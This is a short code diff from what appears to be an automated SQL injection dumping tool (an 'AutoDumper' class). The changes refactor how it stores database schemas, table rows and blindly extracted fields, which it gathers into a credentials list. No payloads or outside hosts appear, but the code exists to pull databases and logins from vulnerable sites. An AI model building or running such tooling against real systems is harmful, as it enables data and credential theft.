@@ -1487,15 +1487,14 @@ class AutoDumper:
                         logger.info(f"[DIOS] Extracted schema via {family_name}: "
                                    f"{len(extracted.get('tables', []))} tables")
                         
-                        # Build a DumpData-like result
-                        dump_data = type('DumpData', (), {
-                            'total_rows': 0,
-                            'tables': {},
-                            'data': [],
-                            'current_db': sqli_result.current_db or '',
-                            'current_user': sqli_result.current_user or '',
-                            'db_version': sqli_result.db_version or '',
-                        })()
+                        # Build a proper DumpedData result
+                        from sqli_dumper import DumpedData
+                        dump_data = DumpedData(
+                            url=url,
+                            dbms=dbms or '',
+                            database=sqli_result.current_db or '',
+                        )
+                        dump_data.raw_dumps.append(f"DIOS via {family_name}")
                         
                         for table_name, columns in extracted.get('tables', {}).items():
                             dump_data.tables[table_name] = columns
@@ -1514,8 +1513,7 @@ class AutoDumper:
                                 session, url, param, original, table, cols, dbms, family_name
                             )
                             if data_rows:
-                                dump_data.data.extend(data_rows)
-                                dump_data.total_rows += len(data_rows)
+                                dump_data.data[table] = data_rows
                         
                         if dump_data.tables:
                             return dump_data
@@ -2136,6 +2134,7 @@ class AutoDumper:
                 try:
                     value = await scanner.extract_field_blind(
                         url, best.parameter, session,
+                        field_name=field_name,
                     )
                     if value and len(value) > 2:
                         parsed.credentials.append({
